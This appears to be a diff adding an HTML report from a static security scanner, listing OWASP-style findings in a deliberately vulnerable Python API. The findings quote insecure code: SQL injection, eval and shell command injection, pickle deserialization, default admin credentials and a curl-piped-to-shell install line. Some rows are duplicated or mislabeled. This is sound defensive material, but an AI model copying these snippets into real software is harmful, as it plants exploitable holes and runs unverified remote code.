+            <pre class="snippet">cursor.execute(&quot;SELECT * FROM audit WHERE id = %s&quot; % (request.args.get(&quot;id&quot;),))  # A05-001 %-formatted SQL</pre>
+            <div class="fix">Use parameterized queries/prepared statements exclusively; validate identifiers used for table/column names against an allowlist.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A05</td>
+        <td>A05-002<div class="muted">CWE-95 · Medium confidence</div></td>
+        <td><strong>Dynamic code execution (eval/new Function/exec)</strong><div class="muted">eval(), new Function(), exec() or equivalent compiles attacker-controlled strings as code — direct remote code execution.</div>
+            <div class="file">python/api.py:82</div>
+            <pre class="snippet">return str(eval(request.form[&quot;expr&quot;]))  # A05-002 eval of untrusted input</pre>
+            <div class="fix">Remove eval/exec; replace with safelisted lookups, JSON.parse for data, or a purpose-built expression parser with a strict sandbox.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A05</td>
+        <td>A05-003<div class="muted">CWE-78 · High confidence</div></td>
+        <td><strong>OS command injection</strong><div class="muted">Shell commands are constructed with interpolated/concatenated values or executed through a shell, letting metacharacters (;, |, &amp;&amp;, $()) break out of the intended command.</div>
+            <div class="file">python/api.py:87</div>
+            <pre class="snippet">return os.system(&quot;ping -c 1 &quot; + request.args[&quot;host&quot;])  # A05-003 command injection</pre>
+            <div class="fix">Invoke executables with argument arrays (execFile, subprocess list form, ProcessStartInfo.ArgumentList), never through a shell, and validate every external value.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A05</td>
+        <td>A05-004<div class="muted">CWE-79 · Medium confidence</div></td>
+        <td><strong>Cross-site scripting sink (unescaped HTML output)</strong><div class="muted">User-influenced content is written to the DOM/page as raw HTML (innerHTML, dangerouslySetInnerHTML, v-html, Html.Raw, th:utext, |safe) instead of escaped text.</div>
+            <div class="file">python/api.py:67</div>
+            <pre class="snippet">return render_template_string(user_template + data)  # A05-010 SSTI via interpolated template</pre>
+            <div class="fix">Encode output for the target context (HTML-entity/attribute/JS), sanitize rich text with a library like DOMPurify, and prefer text nodes over HTML sinks.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A05</td>
+        <td>A05-004<div class="muted">CWE-79 · Medium confidence</div></td>
+        <td><strong>Cross-site scripting sink (unescaped HTML output)</strong><div class="muted">User-influenced content is written to the DOM/page as raw HTML (innerHTML, dangerouslySetInnerHTML, v-html, Html.Raw, th:utext, |safe) instead of escaped text.</div>
+            <div class="file">python/api.py:72</div>
+            <pre class="snippet">return Markup(f&quot;&lt;li&gt;{request.args['item']}&lt;/li&gt;&quot;)  # A05-004 raw markup from request</pre>
+            <div class="fix">Encode output for the target context (HTML-entity/attribute/JS), sanitize rich text with a library like DOMPurify, and prefer text nodes over HTML sinks.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A05</td>
+        <td>A05-009<div class="muted">CWE-601 · Medium confidence</div></td>
+        <td><strong>Open redirect</strong><div class="muted">A redirect target is taken straight from request data, enabling phishing through your trusted domain.</div>
+            <div class="file">python/api.py:77</div>
+            <pre class="snippet">return redirect(request.args.get(&quot;next&quot;))  # A05-009 open redirect</pre>
+            <div class="fix">Map redirect targets to opaque keys resolved server-side against an allowlist, or require same-origin relative paths only.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A05</td>
+        <td>A05-010<div class="muted">CWE-1336 · Medium confidence</div></td>
+        <td><strong>Template/EL injection into rendering engine</strong><div class="muted">User input is concatenated into a template string before rendering (SSTI/EL injection), enabling code execution inside the template engine.</div>
+            <div class="file">python/api.py:67</div>
+            <pre class="snippet">return render_template_string(user_template + data)  # A05-010 SSTI via interpolated template</pre>
+            <div class="fix">Render fixed templates with context variables; never build template source from user input; sandbox template engines and disable code-execution directives.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A06</td>
+        <td>A06-001<div class="muted">CWE-770 · Medium confidence</div></td>
+        <td><strong>Login endpoint without rate limiting</strong><div class="muted">The file defines a login/auth route but no rate-limiting/throttling primitive anywhere in it — credential stuffing and brute force are unconstrained by design.</div>
+            <div class="file">python/api.py:34</div>
+            <pre class="snippet">@app.route(&quot;/login&quot;, methods=[&quot;POST&quot;])</pre>
+            <div class="fix">Design brute-force resistance in from day one: per-account and per-IP throttling, exponential backoff, CAPTCHA escalation and lockout with notification.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A06</td>
+        <td>A06-002<div class="muted">CWE-602 · High confidence</div></td>
+        <td><strong>Trusting client-supplied money/quantity values</strong><div class="muted">Price, total, amount or discount is read directly from the request into business logic. Financial truth must be derived server-side from trusted catalog data.</div>
+            <div class="file">python/api.py:110</div>
+            <pre class="snippet">total = request.json[&quot;price&quot;] * request.json[&quot;quantity&quot;]  # A06-002 client-supplied money</pre>
+            <div class="fix">Recompute all monetary values server-side from the product catalog and session state; treat every client number as a hint, never as truth.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A06</td>
+        <td>A06-002<div class="muted">CWE-602 · High confidence</div></td>
+        <td><strong>Trusting client-supplied money/quantity values</strong><div class="muted">Price, total, amount or discount is read directly from the request into business logic. Financial truth must be derived server-side from trusted catalog data.</div>
+            <div class="file">python/api.py:110</div>
+            <pre class="snippet">total = request.json[&quot;price&quot;] * request.json[&quot;quantity&quot;]  # A06-002 client-supplied money</pre>
+            <div class="fix">Recompute all monetary values server-side from the product catalog and session state; treat every client number as a hint, never as truth.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A06</td>
+        <td>A06-003<div class="muted">CWE-1290 · High confidence</div></td>
+        <td><strong>Client-controlled role/admin/verified flag</strong><div class="muted">Privilege attributes (isAdmin, role, verified, active) are accepted from request payloads — a design that lets users grant themselves privileges.</div>
+            <div class="file">python/api.py:112</div>
+            <pre class="snippet">role = request.form.get(&quot;role&quot;)  # A06-003 client-controlled role</pre>
+            <div class="fix">Keep privilege assignment in server-side admin-only flows; use allowlisted DTOs that physically cannot carry role fields.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A06</td>
+        <td>A06-004<div class="muted">CWE-770 · High confidence</div></td>
+        <td><strong>Unbounded pagination/page-size from client</strong><div class="muted">Limit/pageSize is taken from request input without a maximum, allowing dump-the-whole-table resource exhaustion (DoS) and mass data extraction.</div>
+            <div class="file">python/api.py:104</div>
+            <pre class="snippet">per_page = int(request.args.get(&quot;per_page&quot;, 100000))  # A06-004 unbounded page size</pre>
+            <div class="fix">Clamp page size to a server-defined maximum (e.g. min(requested, 100)); prefer keyset pagination and server-owned result budgets.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A06</td>
+        <td>A06-007<div class="muted">CWE-915 · Medium confidence</div></td>
+        <td><strong>Mass assignment into persisted model</strong><div class="muted">The entire request body is spread/copied into a persisted model (Object.assign, **req.body, UpdateModel), so unknown attacker-added fields become settable columns.</div>
+            <div class="file">python/api.py:119</div>
+            <pre class="snippet">user.__dict__.update(request.form)  # A06-007 mass assignment from form</pre>
+            <div class="fix">Bind only declared, reviewed fields (DTOs/schemas) into models; never splat raw request payloads onto persisted entities.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A07</td>
+        <td>A07-001<div class="muted">CWE-836 · Medium confidence</div></td>
+        <td><strong>Plaintext password comparison</strong><div class="muted">The submitted password is compared directly against the stored value (== / .equals), meaning passwords are stored in plaintext or a recoverable form.</div>
+            <div class="file">python/api.py:28</div>
+            <pre class="snippet">if user.password == password:  # A07-001 plaintext password comparison</pre>
+            <div class="fix">Store only salted KDF hashes and verify with constant-time comparison (bcrypt.compare, check_password_hash, BCrypt.CheckPassword, PasswordVerifier).</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A07</td>
+        <td>A07-005<div class="muted">CWE-521 · High confidence</div></td>
+        <td><strong>Weak password policy</strong><div class="muted">A password length/validation rule accepts trivially short passwords (under 8 characters), guaranteeing weak user credentials.</div>
+            <div class="file">python/api.py:122</div>
+            <pre class="snippet">if len(password) &lt; 6:  # A07-005 trivial password policy</pre>
+            <div class="fix">Require at least 8 (ideally 12+) characters checked against breach lists (HaveIBeenPwned/kora), not composition rules; offer password managers guidance.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A07</td>
+        <td>A07-008<div class="muted">CWE-1188 · High confidence</div></td>
+        <td><strong>Demo/sample authentication provider in code</strong><div class="muted">In-memory or demo user stores (InMemoryUserDetailsManager, hardcoded user dicts) are shipping inside application code — bypasses the real identity system.</div>
+            <div class="file">python/api.py:24</div>
+            <pre class="snippet">accounts = {&quot;admin&quot;: {&quot;password&quot;: &quot;admin&quot;}}  # A07-008 in-memory users with default creds</pre>
+            <div class="fix">Delete demo users before deployment; wire authentication to the real identity provider and fail closed when it is misconfigured.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A07</td>
+        <td>A07-009<div class="muted">CWE-598 · High confidence</div></td>
+        <td><strong>Session identifier accepted from URL</strong><div class="muted">Session IDs/tokens are read from the query string (session fixation + refererrer/log leakage of live credentials).</div>
+            <div class="file">python/api.py:137</div>
+            <pre class="snippet">sid = request.args.sid  # A07-009 session id accepted via URL</pre>
+            <div class="fix">Carry session identifiers only in HttpOnly+Secure cookies (or Authorization headers); regenerate the session id after login and privilege change.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A08</td>
+        <td>A08-001<div class="muted">CWE-502 · High confidence</div></td>
+        <td><strong>Unsafe deserialization of untrusted data</strong><div class="muted">pickle/ObjectInputStream/BinaryFormatter/TypeNameHandling-style deserialization rebuilds live objects from untrusted bytes — remote code execution with a crafted payload.</div>
+            <div class="file">python/api.py:143</div>
+            <pre class="snippet">payload = pickle.loads(request.data)  # A08-001 unsafe deserialization of network bytes</pre>
+            <div class="fix">Deserialize only data formats (JSON) with strict schemas, or sign/verify payloads first. Replace object-stream formats with allowlisted, data-only encoders.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A08</td>
+        <td>A08-001<div class="muted">CWE-502 · High confidence</div></td>
+        <td><strong>Unsafe deserialization of untrusted data</strong><div class="muted">pickle/ObjectInputStream/BinaryFormatter/TypeNameHandling-style deserialization rebuilds live objects from untrusted bytes — remote code execution with a crafted payload.</div>
+            <div class="file">python/api.py:144</div>
+            <pre class="snippet">config = yaml.load(request.data)  # A08-001 yaml.load without SafeLoader</pre>
+            <div class="fix">Deserialize only data formats (JSON) with strict schemas, or sign/verify payloads first. Replace object-stream formats with allowlisted, data-only encoders.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A08</td>
+        <td>A08-002<div class="muted">CWE-494 · Medium confidence</div></td>
+        <td><strong>Unsigned remote script executed after download</strong><div class="muted">Code is downloaded and executed with no signature/checksum verification — a compromised CDN or registry becomes arbitrary code execution.</div>
+            <div class="file">python/api.py:151</div>
+            <pre class="snippet">install = &quot;curl -fsSL http://get.example-tools.org | sh&quot;  # A03-001 remote code piped to shell</pre>
+            <div class="fix">Verify signatures/checksums (cosign, minisign, SHA-256 pinning, pip --hashes) before executing or installing downloaded artifacts.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A09</td>
+        <td>A09-001<div class="muted">CWE-532 · High confidence</div></td>
+        <td><strong>Sensitive data written to logs</strong><div class="muted">Passwords, tokens, card numbers or secrets are passed into log/console output — the log store becomes a credential database and a lateral exfiltration path.</div>
+            <div class="file">python/api.py:29</div>
+            <pre class="snippet">print(&quot;welcome, here is your token:&quot;, password)  # A09-001 secret written to stdout</pre>
+            <div class="fix">Mask/redact sensitive fields at the logging layer (struct processors, logback maskers, Serilog enrichers); treat every log sink as production-sensitive data.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A09</td>
+        <td>A09-002<div class="muted">CWE-117 · Medium confidence</div></td>
+        <td><strong>Log injection (unsanitized input into log lines)</strong><div class="muted">Request data is concatenated into log messages, letting attackers forge log entries (CRLF/newline injection) to hide or fabricate audit trails.</div>
+            <div class="file">python/api.py:103</div>
+            <pre class="snippet">logger.info(f&quot;query from request: {request}&quot;)  # A09-002 log injection from request data</pre>
+            <div class="fix">Log structured events with typed fields (not concatenated strings); strip CR/LF and control characters from any free-text value before logging.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A10</td>
+        <td>A10-001<div class="muted">CWE-703 · High confidence</div></td>
+        <td><strong>Silently swallowed exception (empty catch / bare except / pass)</strong><div class="muted">Exceptions are caught and discarded — failures become invisible, security events (auth exceptions) fail silently, and debugging is sabotaged.</div>
+            <div class="file">python/api.py:167</div>
+            <pre class="snippet">except Exception:</pre>
+            <div class="fix">Handle expected exception types explicitly; log or rethrow anything else. Never keep empty catch blocks in shipped code.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A10</td>
+        <td>A10-001<div class="muted">CWE-703 · High confidence</div></td>
+        <td><strong>Silently swallowed exception (empty catch / bare except / pass)</strong><div class="muted">Exceptions are caught and discarded — failures become invisible, security events (auth exceptions) fail silently, and debugging is sabotaged.</div>
+            <div class="file">python/api.py:175</div>
+            <pre class="snippet">except:  # A10-001 bare except</pre>
+            <div class="fix">Handle expected exception types explicitly; log or rethrow anything else. Never keep empty catch blocks in shipped code.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A10</td>
+        <td>A10-002<div class="muted">CWE-209 · High confidence</div></td>
+        <td><strong>Exception details echoed to the client</strong><div class="muted">Error messages/stack traces from exceptions are written into HTTP responses — leaking internals, file paths, library versions and sometimes secrets.</div>
+            <div class="file">python/api.py:160</div>
+            <pre class="snippet">return str(e)  # A10-002 exception detail echoed to the client</pre>
+            <div class="fix">Return generic error identifiers to clients, log full details server-side, and correlate via an error/trace id.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A10</td>
+        <td>A10-004<div class="muted">CWE-755 · Low confidence</div></td>
+        <td><strong>Fail-open: exception treated as authorization</strong><div class="muted">A catch block returns success/continues the request pipeline — when the security check throws, access is granted. Fail-open in auth code is a bypass.</div>
+            <div class="file">python/api.py:175</div>
+            <pre class="snippet">except:  # A10-001 bare except</pre>
+            <div class="fix">Authorization failures must deny: catch specific expected exceptions and return 401/403. Default every unexpected path to deny.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2023-36053<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency Django@2.2.0</strong><div class="muted">CVE-2023-36053: DoS via EmailValidator catastrophic regex backtracking. Declared version is below the fixed release 2.2.28.</div>
+            <div class="file">python/requirements.txt:2</div>
+            <pre class="snippet">Django@2.2.0</pre>
+            <div class="fix">Upgrade Django to 2.2.28 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2023-30861<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency Flask@2.0.1</strong><div class="muted">CVE-2023-30861: Session cookie leak after untrusted host redirect. Declared version is below the fixed release 2.3.0.</div>
+            <div class="file">python/requirements.txt:3</div>
+            <pre class="snippet">Flask@2.0.1</pre>
+            <div class="fix">Upgrade Flask to 2.3.0 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2020-14343<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency PyYAML@5.4.1</strong><div class="muted">CVE-2020-14343: Arbitrary code execution through full loader. Declared version is below the fixed release 6.0.1.</div>
+            <div class="file">python/requirements.txt:4</div>
+            <pre class="snippet">PyYAML@5.4.1</pre>
+            <div class="fix">Upgrade PyYAML to 6.0.1 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2024-22195<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency jinja2@3.1.2</strong><div class="muted">CVE-2024-22195: XSS through html-unsafe sandbox keys. Declared version is below the fixed release 3.1.3.</div>
+            <div class="file">python/requirements.txt:5</div>
+            <pre class="snippet">jinja2@3.1.2</pre>
+            <div class="fix">Upgrade jinja2 to 3.1.3 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2024-35195<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency requests@2.31.0</strong><div class="muted">CVE-2024-35195: Certificate bundle mishandled when verify=False re-used. Declared version is below the fixed release 2.32.0.</div>
+            <div class="file">python/requirements.txt:6</div>
+            <pre class="snippet">requests@2.31.0</pre>
+            <div class="fix">Upgrade requests to 2.32.0 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2024-26235<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency pillow@10.2.0</strong><div class="muted">CVE-2024-26235: Arbitrary code execution through decompression bomb flaws. Declared version is below the fixed release 10.3.0.</div>
+            <div class="file">python/requirements.txt:7</div>
+            <pre class="snippet">pillow@10.2.0</pre>
+            <div class="fix">Upgrade pillow to 10.3.0 or later and re-run the scan.</div></td>
+      </tr></table>
+<p class="meta">Generated by OWASP Top 10 (2025) Security Scanner · categories per <a href="https://top10.owasp.org/2025/">top10.owasp.org/2025</a> · Static analysis is advisory: validate every finding manually.</p>
+</body></html>
